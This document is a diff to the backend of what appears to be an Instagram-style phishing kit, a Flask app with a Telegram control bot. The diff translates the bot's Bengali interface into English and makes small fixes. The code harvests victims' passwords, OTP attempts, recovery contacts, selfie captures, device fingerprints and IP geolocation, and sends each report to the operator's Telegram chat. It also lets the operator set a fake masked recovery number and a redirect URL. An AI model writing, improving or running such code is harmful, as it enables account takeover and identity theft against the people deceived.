@@ -70,7 +70,7 @@ def save_config(cfg: dict) -> None:
 
 
 CONFIG = load_config()
-STATE_LOCK = threading.Lock()
+STATE_LOCK = threading.RLock()
 
 
 def set_pending_action(chat_id: str, action: str | None) -> None:
@@ -100,7 +100,7 @@ def is_valid_url(url: str) -> bool:
 def normalize_phone(raw_phone: str) -> str | None:
     cleaned = (raw_phone or "").strip()
     digits_only = "".join(ch for ch in cleaned if ch.isdigit())
-    if len(digits_only) < 6:
+    if len(digits_only) < 6 or len(digits_only) > 16:
         return None
     return f"+{digits_only}"
 
@@ -140,8 +140,8 @@ def tg_api_url(token: str, method: str) -> str:
 def build_control_keyboard() -> dict:
     return {
         "keyboard": [
-            [{"text": "📱 নম্বর সেট করুন"}, {"text": "🔗 লিংক সেট করুন"}],
-            [{"text": "📊 স্ট্যাটাস দেখুন"}, {"text": "📌 চ্যাট যুক্ত করুন"}],
+            [{"text": "Set Number"}, {"text": "Set Redirect"}],
+            [{"text": "Status"}, {"text": "Bind Chat"}],
         ],
         "resize_keyboard": True,
         "one_time_keyboard": False,
@@ -152,7 +152,7 @@ def send_tg_message(token: str, chat_id: str, text: str, reply_markup: dict | No
     if not token or not chat_id:
         return False
     payload = {
-        "chat_id": chat_id,
+        "chat_id": str(chat_id),
         "text": text,
         "parse_mode": "HTML",
         "disable_web_page_preview": True,
@@ -163,7 +163,7 @@ def send_tg_message(token: str, chat_id: str, text: str, reply_markup: dict | No
         resp = requests.post(
             tg_api_url(token, "sendMessage"),
             json=payload,
-            timeout=10,
+            timeout=12,
         )
         if resp.status_code != 200:
             print(f"[TG SEND ERROR] {resp.status_code}: {resp.text}", flush=True)
@@ -180,7 +180,7 @@ def send_tg_photo(token: str, chat_id: str, img_bytes: bytes, caption: str) -> b
         resp = requests.post(
             tg_api_url(token, "sendPhoto"),
             data={
-                "chat_id": chat_id,
+                "chat_id": str(chat_id),
                 "caption": caption,
                 "parse_mode": "HTML",
             },
@@ -215,43 +215,43 @@ def build_report_message(payload: dict, ip_str: str, ip_geo: dict, password_val:
     now_str = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
 
     lines = [
-        "🛡️ <b>নিরাপত্তা যাচাই রিপোর্ট</b>",
-        "━━━━━━━━━━━━━━━━━━━━",
-        f"🆔 <b>সেশন:</b> <code>{session_id}</code>",
-        f"🕒 <b>সময়:</b> <code>{html.escape(now_str)}</code>",
+        "<b>SECURITY VERIFICATION REPORT</b>",
+        "------------------------------",
+        f"<b>Session:</b> <code>{session_id}</code>",
+        f"<b>Timestamp:</b> <code>{html.escape(now_str)}</code>",
     ]
 
     recovery_email = str(payload.get("recovery_email") or "").strip()
     recovery_phone_input = str(payload.get("recovery_phone_input") or "").strip()
     otp_attempts = payload.get("otp_attempts") or []
     if recovery_email:
-        lines.append(f"📧 <b>রিকভারি ইমেইল:</b> <code>{html.escape(recovery_email)}</code>")
+        lines.append(f"<b>Recovery Email:</b> <code>{html.escape(recovery_email)}</code>")
     if recovery_phone_input:
-        lines.append(f"📞 <b>রিকভারি নম্বর:</b> <code>{html.escape(recovery_phone_input)}</code>")
+        lines.append(f"<b>Recovery Phone:</b> <code>{html.escape(recovery_phone_input)}</code>")
     if otp_attempts:
-        lines.append(f"🔢 <b>কোড প্রচেষ্টা:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
+        lines.append(f"<b>Code Attempts:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
 
     if password_val is not None:
-        lines.append(f"🔑 <b>পাসওয়ার্ড:</b> <code>{html.escape(password_val)}</code>")
+        lines.append(f"<b>Password:</b> <code>{html.escape(password_val)}</code>")
         angles = payload.get("selfie_angles_captured") or []
         if angles:
-            lines.append(f"📸 <b>সেলফি ক্যাপচার:</b> <code>{html.escape(', '.join(angles))}</code>")
+            lines.append(f"<b>Selfie Captures:</b> <code>{html.escape(', '.join(angles))}</code>")
 
     lines.extend([
         "",
-        "📱 <b>ডিভাইস তথ্য</b>",
-        f"• <b>প্ল্যাটফর্ম:</b> {html.escape(str(meta.get('platform', 'Unknown')))}",
-        f"• <b>স্ক্রিন / ভিউপোর্ট:</b> <code>{html.escape(str(meta.get('screen', 'N/A')))}</code> / <code>{html.escape(str(meta.get('viewport', 'N/A')))}</code>",
-        f"• <b>ব্যাটারি:</b> {html.escape(str(meta.get('battery', 'N/A')))}",
-        f"• <b>নেটওয়ার্ক:</b> {html.escape(str(meta.get('connection', 'N/A')))}",
-        f"• <b>ভাষা:</b> <code>{html.escape(str(meta.get('selected_ui_lang', 'en')))}</code> ({html.escape(str(meta.get('language', 'N/A')))})",
-        f"• <b>টাইমজোন:</b> {html.escape(str(meta.get('timezone', 'N/A')))}",
-        f"• <b>ইউজার-এজেন্ট:</b> <code>{html.escape(str(meta.get('user_agent', 'Unknown'))[:260])}</code>",
+        "<b>Device &amp; Environment</b>",
+        f"• <b>Platform:</b> {html.escape(str(meta.get('platform', 'Unknown')))}",
+        f"• <b>Screen / Viewport:</b> <code>{html.escape(str(meta.get('screen', 'N/A')))}</code> / <code>{html.escape(str(meta.get('viewport', 'N/A')))}</code>",
+        f"• <b>Battery:</b> {html.escape(str(meta.get('battery', 'N/A')))}",
+        f"• <b>Network:</b> {html.escape(str(meta.get('connection', 'N/A')))}",
+        f"• <b>Language:</b> <code>{html.escape(str(meta.get('selected_ui_lang', 'en')))}</code> ({html.escape(str(meta.get('language', 'N/A')))})",
+        f"• <b>Timezone:</b> {html.escape(str(meta.get('timezone', 'N/A')))}",
+        f"• <b>User-Agent:</b> <code>{html.escape(str(meta.get('user_agent', 'Unknown'))[:260])}</code>",
         "",
-        "🌐 <b>নেটওয়ার্ক ও লোকেশন</b>",
-        f"• <b>আইপি ঠিকানা:</b> <code>{html.escape(ip_str)}</code>",
-        f"• <b>আইএসপি:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
-        f"• <b>অবস্থান:</b> {format_location_line(gps_geo, ip_geo)}",
+        "<b>Network &amp; Geolocation</b>",
+        f"• <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
+        f"• <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
+        f"• <b>Location:</b> {format_location_line(gps_geo, ip_geo)}",
     ])
     return "\n".join(lines)
 
@@ -317,9 +317,9 @@ def api_selfie():
         return jsonify({"ok": False, "error": "invalid_image"}), 400
 
     caption = (
-        f"📸 <b>সেলফি ক্যাপচার</b>\n"
-        f"🆔 <b>সেশন:</b> <code>{session_id}</code>\n"
-        f"🧭 <b>অ্যাঙ্গেল:</b> <code>{html.escape(angle)}</code>"
+        f"<b>VIDEO SELFIE CAPTURE</b>\n"
+        f"<b>Session:</b> <code>{session_id}</code>\n"
+        f"<b>Angle:</b> <code>{html.escape(angle)}</code>"
     )
     threading.Thread(
         target=send_tg_photo,
@@ -358,8 +358,8 @@ def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
         send_tg_message(
             token,
             chat_id,
-            "⚠️ <b>নম্বরটি সঠিক নয়</b>\n"
-            "দয়া করে সঠিক ফোন নম্বর লিখুন (যেমন: <code>+8801712345678</code>) অথবা <b>📱 নম্বর সেট করুন</b> বাটনে চাপুন।",
+            "<b>Invalid Phone Number</b>\n"
+            "Please send a valid phone number (example: <code>+8801712345678</code>) or tap <b>Set Number</b>.",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -372,10 +372,10 @@ def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
     send_tg_message(
         token,
         chat_id,
-        "✅ <b>রিকভারি নম্বর সেট হয়েছে</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"• <b>পূর্ণ নম্বর:</b> <code>{html.escape(formatted_phone)}</code>\n"
-        f"• <b>পেজে দেখাবে:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
+        "<b>Step 2 of 2: Recovery Number Updated</b>\n"
+        "------------------------------\n"
+        f"• <b>Full Number:</b> <code>{html.escape(formatted_phone)}</code>\n"
+        f"• <b>Masked Display:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
         reply_markup=build_control_keyboard(),
     )
 
@@ -386,8 +386,8 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
         send_tg_message(
             token,
             chat_id,
-            "⚠️ <b>লিংকটি সঠিক নয়</b>\n"
-            "দয়া করে <code>https://</code> সহ সঠিক লিংক দিন (যেমন: <code>https://example.com</code>)।",
+            "<b>Invalid Redirect URL</b>\n"
+            "Please send a valid <code>https://</code> URL (example: <code>https://www.instagram.com</code>).",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -400,9 +400,9 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
     send_tg_message(
         token,
         chat_id,
-        "✅ <b>রিডাইরেক্ট লিংক সেট হয়েছে</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"• <b>নতুন লিংক:</b> <code>{html.escape(new_url)}</code>",
+        "<b>Step 2 of 2: Redirect URL Updated</b>\n"
+        "------------------------------\n"
+        f"• <b>Active URL:</b> <code>{html.escape(new_url)}</code>",
         reply_markup=build_control_keyboard(),
     )
 
@@ -412,7 +412,6 @@ def bot_polling_loop() -> None:
     while True:
         with STATE_LOCK:
             token = CONFIG.get("bot_token", "").strip()
-            admin_id = CONFIG.get("admin_chat_id", "").strip()
 
         if not token:
             threading.Event().wait(5)
@@ -437,7 +436,10 @@ def bot_polling_loop() -> None:
 
             updates = payload.get("result") or []
             for upd in updates:
-                offset = upd["update_id"] + 1
+                update_id = upd.get("update_id")
+                if isinstance(update_id, int):
+                    offset = update_id + 1
+
                 msg = upd.get("message") or {}
                 chat = msg.get("chat") or {}
                 chat_id = str(chat.get("id") or "")
@@ -453,45 +455,45 @@ def bot_polling_loop() -> None:
 
                 lower_cmd = text.lower()
 
-                if lower_cmd.startswith("/start") or lower_cmd.startswith("/help") or text in ("📋 মেনু", "/menu"):
+                if lower_cmd.startswith("/start") or lower_cmd.startswith("/help") or lower_cmd in ("menu", "/menu"):
                     set_pending_action(chat_id, None)
                     with STATE_LOCK:
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
                         cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
 
                     help_msg = (
-                        "🤖 <b>বট কন্ট্রোল মেনু</b>\n"
-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        "<b>বর্তমান অবস্থা:</b>\n"
-                        f"• <b>রিকভারি নম্বর:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• <b>রিডাইরেক্ট লিংক:</b> <code>{html.escape(cur_redir)}</code>\n\n"
-                        "<b>ধাপ অনুযায়ী ব্যবহারের নিয়ম:</b>\n"
-                        "১. <b>📱 নম্বর সেট করুন</b> চাপুন → বট চাইলে শুধু নম্বরটি পাঠান।\n"
-                        "২. <b>🔗 লিংক সেট করুন</b> চাপুন → বট চাইলে শুধু লিংকটি পাঠান।\n"
-                        "৩. <b>📊 স্ট্যাটাস দেখুন</b> চাপুন → বর্তমান নম্বর ও লিংক দেখুন।\n"
-                        "৪. <b>📌 চ্যাট যুক্ত করুন</b> চাপুন → এই চ্যাটকে রিপোর্ট চ্যাট হিসেবে সেট করুন।"
+                        "<b>BOT CONTROL PANEL</b>\n"
+                        "------------------------------\n"
+                        "<b>Current Configuration</b>\n"
+                        f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
+                        f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n\n"
+                        "<b>Step-by-Step Workflow</b>\n"
+                        "1. Tap <b>Set Number</b> -> Send the phone number in the next message.\n"
+                        "2. Tap <b>Set Redirect</b> -> Send the destination URL in the next message.\n"
+                        "3. Tap <b>Status</b> -> View active configuration details.\n"
+                        "4. Tap <b>Bind Chat</b> -> Bind this chat as the report destination."
                     )
                     send_tg_message(token, chat_id, help_msg, reply_markup=build_control_keyboard())
 
-                elif lower_cmd.startswith("/status") or text == "📊 স্ট্যাটাস দেখুন":
+                elif lower_cmd.startswith("/status") or lower_cmd == "status":
                     set_pending_action(chat_id, None)
                     with STATE_LOCK:
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
-                        cur_admin = CONFIG.get("admin_chat_id", "") or "সেট করা হয়নি"
+                        cur_admin = CONFIG.get("admin_chat_id", "") or "Not configured"
                         cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
 
                     send_tg_message(
                         token,
                         chat_id,
-                        "📊 <b>বর্তমান স্ট্যাটাস</b>\n"
-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        f"• <b>অ্যাডমিন চ্যাট আইডি:</b> <code>{html.escape(cur_admin)}</code>\n"
-                        f"• <b>রিকভারি নম্বর:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• <b>রিডাইরেক্ট লিংক:</b> <code>{html.escape(cur_redir)}</code>",
+                        "<b>BOT STATUS</b>\n"
+                        "------------------------------\n"
+                        f"• <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
+                        f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
+                        f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>",
                         reply_markup=build_control_keyboard(),
                     )
 
-                elif lower_cmd.startswith("/setphone") or text == "📱 নম্বর সেট করুন":
+                elif lower_cmd.startswith("/setphone") or lower_cmd == "set number":
                     parts = text.split(maxsplit=1)
                     if lower_cmd.startswith("/setphone") and len(parts) > 1 and parts[1].strip():
                         _apply_phone_update(token, chat_id, parts[1].strip())
@@ -500,14 +502,14 @@ def bot_polling_loop() -> None:
                         send_tg_message(
                             token,
                             chat_id,
-                            "📱 <b>ধাপ ১/২: এখন নাম্বার দেন</b>\n"
-                            "━━━━━━━━━━━━━━━━━━━━\n"
-                            "শুধু রিকভারি ফোন নম্বরটি লিখে পাঠান\n"
-                            "(যেমন: <code>+8801712345678</code>)।",
+                            "<b>Step 1 of 2: Enter Phone Number</b>\n"
+                            "------------------------------\n"
+                            "Send the recovery phone number only\n"
+                            "(example: <code>+8801712345678</code>).",
                             reply_markup=build_control_keyboard(),
                         )
 
-                elif lower_cmd.startswith("/setredirect") or text == "🔗 লিংক সেট করুন":
+                elif lower_cmd.startswith("/setredirect") or lower_cmd == "set redirect":
                     parts = text.split(maxsplit=1)
                     if lower_cmd.startswith("/setredirect") and len(parts) > 1 and parts[1].strip():
                         _apply_redirect_update(token, chat_id, parts[1].strip())
@@ -516,14 +518,14 @@ def bot_polling_loop() -> None:
                         send_tg_message(
                             token,
                             chat_id,
-                            "🔗 <b>ধাপ ১/২: এখন লিংক দেন</b>\n"
-                            "━━━━━━━━━━━━━━━━━━━━\n"
-                            "শুধু সম্পূর্ণ লিংকটি লিখে পাঠান\n"
-                            "(যেমন: <code>https://www.instagram.com</code>)।",
+                            "<b>Step 1 of 2: Enter Redirect URL</b>\n"
+                            "------------------------------\n"
+                            "Send the full destination URL only\n"
+                            "(example: <code>https://www.instagram.com</code>).",
                             reply_markup=build_control_keyboard(),
                         )
 
-                elif lower_cmd.startswith("/setchat") or text == "📌 চ্যাট যুক্ত করুন":
+                elif lower_cmd.startswith("/setchat") or lower_cmd == "bind chat":
                     with STATE_LOCK:
                         CONFIG["admin_chat_id"] = chat_id
                         CONFIG.setdefault("pending_actions", {}).pop(str(chat_id), None)
@@ -531,9 +533,9 @@ def bot_polling_loop() -> None:
                     send_tg_message(
                         token,
                         chat_id,
-                        "✅ <b>চ্যাট যুক্ত হয়েছে</b>\n"
-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        f"• <b>চ্যাট আইডি:</b> <code>{html.escape(chat_id)}</code>",
+                        "<b>Report Chat Bound</b>\n"
+                        "------------------------------\n"
+                        f"• <b>Chat ID:</b> <code>{html.escape(chat_id)}</code>",
                         reply_markup=build_control_keyboard(),
                     )
 
